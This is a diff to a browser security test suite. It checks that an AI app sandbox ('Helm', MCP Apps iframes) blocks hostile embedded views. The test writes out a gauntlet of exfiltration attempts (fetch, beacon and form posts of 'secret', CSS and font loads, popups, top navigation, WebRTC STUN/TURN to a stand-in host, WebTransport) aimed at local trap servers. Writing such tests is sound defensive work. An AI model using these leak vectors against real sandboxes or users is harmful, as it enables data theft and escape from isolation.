@@ -2,6 +2,7 @@ import { afterAll, beforeAll, describe, expect, test } from "bun:test";
 import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join, resolve } from "node:path";
+import { SANDBOX_SHELL_HEADERS } from "@helm/protocol";
 
 const CHROME_CANDIDATES = [
   process.env.CHROME_PATH,
@@ -163,7 +164,9 @@ import { UiPart } from "../components/chat/UiPart";
 
 describe.skipIf(!CHROME_BIN)("Real Headless Chrome sandbox security & MCP Apps attacks", () => {
   let trapHits: string[] = [];
+  let udpTrapHits: string[] = [];
   let trapServer: ReturnType<typeof Bun.serve>;
+  let trapUdp: { port: number; close(): void };
   let hostServer: ReturnType<typeof Bun.serve>;
   let hostUrl = "";
   let trapOrigin = "";
@@ -172,6 +175,16 @@ describe.skipIf(!CHROME_BIN)("Real Headless Chrome sandbox security & MCP Apps a
   beforeAll(async () => {
     const bundleJs = await buildHarnessBundle();
     const sandboxShellHtml = readFileSync(join(DESKTOP_ROOT, "public/app-sandbox.html"), "utf8");
+
+    trapUdp = await Bun.udpSocket({
+      hostname: "127.0.0.1",
+      port: 0,
+      socket: {
+        data(_sock, buf, port, addr) {
+          udpTrapHits.push(`UDP ${addr}:${port} (${buf.byteLength}B)`);
+        },
+      },
+    });
 
     trapServer = Bun.serve({
       port: 0,
@@ -219,7 +232,7 @@ describe.skipIf(!CHROME_BIN)("Real Headless Chrome sandbox security & MCP Apps a
           return new Response(sandboxShellHtml, {
             headers: {
               "content-type": "text/html; charset=utf-8",
-              "content-security-policy": "sandbox allow-scripts; frame-ancestors 'self'",
+              ...SANDBOX_SHELL_HEADERS,
               "x-content-type-options": "nosniff",
             },
           });
@@ -264,6 +277,7 @@ describe.skipIf(!CHROME_BIN)("Real Headless Chrome sandbox security & MCP Apps a
     if (chrome?.userDataDir) rmSync(chrome.userDataDir, { recursive: true, force: true });
     hostServer?.stop(true);
     trapServer?.stop(true);
+    trapUdp?.close();
   });
 
   test("1. blocks reading parent DOM/API, cookies, localStorage/sessionStorage, network (fetch/XHR/WS/beacon/img/CSS/font/script/iframe/prefetch/DNS), top-nav, self-nav, popups, and forms", async () => {
@@ -644,7 +658,260 @@ describe.skipIf(!CHROME_BIN)("Real Headless Chrome sandbox security & MCP Apps a
     expect(res.errorFallbackShown).toBe(true);
   }, 15_000);
 
-  test("5. endless loop (while(true){}) does NOT freeze Helm's parent page, and watchdog unmounts it to show fallback", async () => {
+  test("5. Connection-Allowlist: () keeps view scripts, postMessage, resize, data: and blob: images working while blocking WebRTC from srcdoc/about:blank children, TURN hostnames, preconnect/dns-prefetch, WebTransport, clipboard, storage, workers, and iframes", async () => {
+    trapHits = [];
+    udpTrapHits = [];
+
+    const res = await chrome.cdp.eval<{
+      working: {
+        scriptRan: boolean;
+        postMessageWorked: boolean;
+        iframeHeight: number;
+        dataImgLoaded: boolean;
+        blobImgLoaded: boolean;
+      };
+      attacks: {
+        origin: string;
+        fetchBlocked: boolean;
+        imageBlocked: boolean;
+        popupBlocked: boolean;
+        topNavBlocked: boolean;
+        clipboardBlocked: boolean;
+        storageBlocked: boolean;
+        workersBlocked: boolean;
+        directWebRtcBlocked: boolean;
+        srcdocScriptRan: boolean;
+        aboutBlankBlocked: boolean;
+        webTransportBlocked: boolean;
+        srcdocWebTransportAttempted: boolean;
+        turnHostnameAttempted: boolean;
+      };
+      parentUrl: string;
+    }>(`(async () => {
+      const { React, createRoot, AppSandboxFrame } = window.__HELM_TEST__;
+      const trap = ${JSON.stringify(trapOrigin)};
+      const trapPort = ${trapServer.port};
+      const udpPort = ${trapUdp.port};
+      const rootEl = document.getElementById("root");
+      const root = createRoot(rootEl);
+
+      // 1x1 transparent PNG
+      const pngDataUrl = "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=";
+      const svgBlobMarkup = '<svg xmlns="http://www.w3.org/2000/svg" width="4" height="4"><rect width="4" height="4" fill="green"/></svg>';
+
+      const okHtml = [
+        '<div id="tall" style="height:260px">Working view</div>',
+        '<img id="dimg" src="' + pngDataUrl + '">',
+        '<img id="bimg">',
+        '<script>',
+        '(async function () {',
+        '  var dimg = document.getElementById("dimg");',
+        '  var bimg = document.getElementById("bimg");',
+        '  var loadImg = function (el) {',
+        '    return new Promise(function (resolve) {',
+        '      if (el.complete && el.naturalWidth > 0) return resolve(true);',
+        '      el.onload = function () { resolve(el.naturalWidth > 0); };',
+        '      el.onerror = function () { resolve(false); };',
+        '      setTimeout(function () { resolve(el.naturalWidth > 0); }, 1000);',
+        '    });',
+        '  };',
+        '  var blob = new Blob([' + JSON.stringify(svgBlobMarkup) + '], { type: "image/svg+xml" });',
+        '  bimg.src = URL.createObjectURL(blob);',
+        '  var dataImgLoaded = await loadImg(dimg);',
+        '  var blobImgLoaded = await loadImg(bimg);',
+        '  var initOk = await new Promise(function (resolve) {',
+        '    var onMsg = function (ev) {',
+        '      if (ev.data && ev.data.jsonrpc === "2.0" && ev.data.id === "init-check" && ev.data.result) {',
+        '        window.removeEventListener("message", onMsg);',
+        '        resolve(true);',
+        '      }',
+        '    };',
+        '    window.addEventListener("message", onMsg);',
+        '    window.parent.postMessage({ jsonrpc: "2.0", id: "init-check", method: "ui/initialize", params: {} }, "*");',
+        '    setTimeout(function () { resolve(false); }, 2000);',
+        '  });',
+        '  window.parent.postMessage({ jsonrpc: "2.0", method: "notifications/message", params: { level: "info", data: { kind: "working", scriptRan: true, postMessageWorked: initOk, dataImgLoaded: dataImgLoaded, blobImgLoaded: blobImgLoaded } } }, "*");',
+        '})();',
+        '<\\/script>',
+      ].join("\\n");
+
+      const workingReport = await new Promise((resolve, reject) => {
+        const timer = setTimeout(() => reject(new Error("Working view did not report under Connection-Allowlist: ()")), 5000);
+        const onMsg = (ev) => {
+          if (ev.data && ev.data.jsonrpc === "2.0" && ev.data.method === "notifications/message" && ev.data.params?.data?.kind === "working") {
+            clearTimeout(timer);
+            window.removeEventListener("message", onMsg);
+            resolve(ev.data.params.data);
+          }
+        };
+        window.addEventListener("message", onMsg);
+        root.render(React.createElement(AppSandboxFrame, {
+          automationId: "conn_allowlist_ok",
+          html: okHtml,
+          autoHeight: true,
+        }));
+      });
+      await new Promise((r) => setTimeout(r, 250));
+      const workingIframe = rootEl.querySelector("iframe");
+      const workingHeight = workingIframe ? parseInt(workingIframe.style.height, 10) : 0;
+
+      const srcdocScript = [
+        "(async function(){",
+        "  var wtAttempted=false, turnAttempted=false;",
+        "  try {",
+        "    var p = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:" + udpPort + "' }, { urls: 'turn:leak-turn.example.invalid:" + udpPort + "', username: 'u', credential: 'p' }] });",
+        "    turnAttempted = true;",
+        "    p.createDataChannel('x');",
+        "    var o = await p.createOffer();",
+        "    await p.setLocalDescription(o);",
+        "  } catch (e) {}",
+        "  try {",
+        "    if (typeof WebTransport !== 'undefined') {",
+        "      wtAttempted = true;",
+        "      var wt = new WebTransport('https://127.0.0.1:" + udpPort + "/wt');",
+        "      await wt.ready.catch(function(){});",
+        "    }",
+        "  } catch (e) {}",
+        "  parent.postMessage({ child: 'srcdoc', wtAttempted: wtAttempted, turnAttempted: turnAttempted }, '*');",
+        "})();",
+      ].join("");
+      const srcdocHtmlJson = JSON.stringify("<scr" + "ipt>" + srcdocScript + "</scr" + "ipt>").replace(/</g, "\\\\u003c");
+
+      // Now run the full hostile gauntlet (11 vectors + srcdoc WebRTC + about:blank WebRTC + TURN hostname + preconnect/dns-prefetch + WebTransport).
+      const hostileHtml = [
+        '<link rel="preconnect" href="' + trap + '">',
+        '<link rel="dns-prefetch" href="//127.0.0.1:' + trapPort + '">',
+        '<link rel="stylesheet" href="' + trap + '/style.css">',
+        '<style>@import url("' + trap + '/imp.css"); @font-face { font-family: T; src: url("' + trap + '/f.woff2"); } .t { background-image: url("' + trap + '/bg.png"); font-family: T; }</style>',
+        '<div class="t">hostile</div>',
+        '<img src="' + trap + '/img.png">',
+        '<iframe src="' + trap + '/ext-frame"></iframe>',
+        '<form id="hf" action="' + trap + '/form" method="POST"><input name="s" value="secret"><button id="hb" type="submit">Go</button></form>',
+        '<a id="ha" target="_top" href="' + trap + '/top">Top</a>',
+        '<script>',
+        '(async function () {',
+        '  var r = { kind: "attacks", origin: window.origin };',
+        '  function blocked(fn) { try { fn(); return false; } catch (e) { return true; } }',
+        '  try { await fetch("' + trap + '/fetch"); r.fetchBlocked = false; } catch (e) { r.fetchBlocked = true; }',
+        '  try { navigator.sendBeacon("' + trap + '/beacon", "secret"); } catch (e) {}',
+        '  r.imageBlocked = await new Promise(function (resolve) { var i = new Image(); i.onload = function () { resolve(false); }; i.onerror = function () { resolve(true); }; i.src = "' + trap + '/dyn.png"; setTimeout(function () { resolve(true); }, 400); });',
+        '  var l1 = document.createElement("link"); l1.rel = "preconnect"; l1.href = "' + trap + '"; document.head.appendChild(l1);',
+        '  var l2 = document.createElement("link"); l2.rel = "dns-prefetch"; l2.href = "//127.0.0.1:' + trapPort + '"; document.head.appendChild(l2);',
+        '  try { document.getElementById("hf").submit(); } catch (e) {}',
+        '  try { document.getElementById("hb").click(); } catch (e) {}',
+        '  var pop = null; try { pop = window.open("' + trap + '/pop", "_blank"); } catch (e) {}',
+        '  r.popupBlocked = pop === null;',
+        '  r.topNavBlocked = blocked(function () { window.top.location.href = "' + trap + '/top"; });',
+        '  try { document.getElementById("ha").click(); } catch (e) {}',
+        '  var cr = false, cw = false; try { await navigator.clipboard.readText(); } catch (e) { cr = true; } try { await navigator.clipboard.writeText("x"); } catch (e) { cw = true; }',
+        '  r.clipboardBlocked = cr && cw;',
+        '  var idbBlocked = await new Promise(function (resolve) { try { var q = indexedDB.open("x", 1); q.onsuccess = function () { resolve(false); }; q.onerror = function () { resolve(true); }; } catch (e) { resolve(true); } });',
+        '  var cacheBlocked = await (async function () { try { await caches.open("x"); return false; } catch (e) { return true; } })();',
+        '  r.storageBlocked = blocked(function () { return document.cookie; }) && blocked(function () { localStorage.setItem("a", "b"); }) && blocked(function () { sessionStorage.setItem("a", "b"); }) && idbBlocked && cacheBlocked;',
+        '  var wUrl = blocked(function () { new Worker("' + trap + '/w.js"); });',
+        '  var wBlob = await new Promise(function (resolve) { try { var w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"], { type: "application/javascript" }))); w.onmessage = function () { resolve(false); }; w.onerror = function () { resolve(true); }; setTimeout(function () { resolve(true); }, 300); } catch (e) { resolve(true); } });',
+        '  var sw = await (async function () { try { if (!navigator.serviceWorker) return true; await navigator.serviceWorker.register("' + trap + '/sw.js"); return false; } catch (e) { return true; } })();',
+        '  r.workersBlocked = wUrl && wBlob && sw;',
+        '  r.directWebRtcBlocked = typeof window.RTCPeerConnection === "undefined";',
+        '  r.webTransportBlocked = typeof window.WebTransport === "undefined";',
+
+        '  // WebRTC STUN + TURN hostname + WebTransport inside a fresh srcdoc child frame (proves Connection-Allowlist: () stops it even in a fresh realm).',
+        '  var srcdocRan = false, srcdocWt = false, turnAttempted = false;',
+        '  await new Promise(function (resolve) {',
+        '    var onChild = function (ev) {',
+        '      if (ev.data && ev.data.child === "srcdoc") { srcdocRan = true; srcdocWt = !!ev.data.wtAttempted; turnAttempted = !!ev.data.turnAttempted; window.removeEventListener("message", onChild); resolve(); }',
+        '    };',
+        '    window.addEventListener("message", onChild);',
+        '    var f = document.createElement("iframe");',
+        '    f.srcdoc = ' + srcdocHtmlJson + ';',
+        '    document.body.appendChild(f);',
+        '    setTimeout(resolve, 1500);',
+        '  });',
+        '  r.srcdocScriptRan = srcdocRan;',
+        '  r.srcdocWebTransportAttempted = srcdocWt;',
+        '  r.turnHostnameAttempted = turnAttempted;',
+
+        '  // WebRTC inside an about:blank child frame (opaque-origin sandbox isolates child about:blank into its own opaque origin so contentWindow/contentDocument cannot even be scripted; also verify 0 packets if somehow accessible).',
+        '  var abBlocked = false;',
+        '  try {',
+        '    var ab = document.createElement("iframe");',
+        '    ab.src = "about:blank";',
+        '    document.body.appendChild(ab);',
+        '    var childDoc = ab.contentDocument;',
+        '    var childPc = ab.contentWindow && ab.contentWindow.RTCPeerConnection;',
+        '    if (childPc) {',
+        '      var p2 = new childPc({ iceServers: [{ urls: "stun:127.0.0.1:' + udpPort + '" }] });',
+        '      p2.createDataChannel("y");',
+        '      var o2 = await p2.createOffer();',
+        '      await p2.setLocalDescription(o2);',
+        '    } else if (!childDoc) {',
+        '      abBlocked = true;',
+        '    }',
+        '  } catch (e) {',
+        '    abBlocked = true;',
+        '  }',
+        '  r.aboutBlankBlocked = abBlocked;',
+
+        '  setTimeout(function () {',
+        '    window.parent.postMessage({ jsonrpc: "2.0", method: "notifications/message", params: { level: "info", data: r } }, "*");',
+        '  }, 900);',
+        '})();',
+        '<\\/script>',
+      ].join("\\n");
+
+      const attackReport = await new Promise((resolve, reject) => {
+        const timer = setTimeout(() => reject(new Error("Hostile view did not report")), 6000);
+        const onMsg = (ev) => {
+          if (ev.data && ev.data.jsonrpc === "2.0" && ev.data.method === "notifications/message" && ev.data.params?.data?.kind === "attacks") {
+            clearTimeout(timer);
+            window.removeEventListener("message", onMsg);
+            resolve(ev.data.params.data);
+          }
+        };
+        window.addEventListener("message", onMsg);
+        root.render(React.createElement(AppSandboxFrame, {
+          automationId: "conn_allowlist_hostile",
+          html: hostileHtml,
+          autoHeight: true,
+          onError: (msg) => { clearTimeout(timer); window.removeEventListener("message", onMsg); reject(new Error("Hostile view runtimeError: " + msg)); },
+        }));
+      });
+
+      root.unmount();
+      return {
+        working: { ...workingReport, iframeHeight: workingHeight },
+        attacks: attackReport,
+        parentUrl: location.href,
+      };
+    })()`, 20_000);
+
+    // 1. Prove the sandboxed view itself still works cleanly under Connection-Allowlist: ()
+    expect(res.working.scriptRan).toBe(true);
+    expect(res.working.postMessageWorked).toBe(true);
+    expect(res.working.iframeHeight).toBeGreaterThanOrEqual(250);
+    expect(res.working.dataImgLoaded).toBe(true);
+    expect(res.working.blobImgLoaded).toBe(true);
+
+    // 2. Prove child realms ran their attack scripts AND zero packets escaped!
+    expect(res.parentUrl).toBe(hostUrl);
+    expect(res.attacks.origin).toBe("null");
+    expect(res.attacks.fetchBlocked).toBe(true);
+    expect(res.attacks.imageBlocked).toBe(true);
+    expect(res.attacks.popupBlocked).toBe(true);
+    expect(res.attacks.topNavBlocked).toBe(true);
+    expect(res.attacks.clipboardBlocked).toBe(true);
+    expect(res.attacks.storageBlocked).toBe(true);
+    expect(res.attacks.workersBlocked).toBe(true);
+    expect(res.attacks.directWebRtcBlocked).toBe(true);
+    expect(res.attacks.webTransportBlocked).toBe(true);
+    expect(res.attacks.srcdocScriptRan).toBe(true);
+    expect(res.attacks.aboutBlankBlocked).toBe(true);
+    expect(res.attacks.turnHostnameAttempted).toBe(true);
+    expect(trapHits).toEqual([]);
+    expect(udpTrapHits).toEqual([]);
+  }, 25_000);
+
+  test("6. endless loop (while(true){}) does NOT freeze Helm's parent page, and watchdog unmounts it to show fallback", async () => {
     const hangRes = await chrome.cdp.eval<{
       parentTicksDuringLoop: number;
       parentMaxLagMs: number;
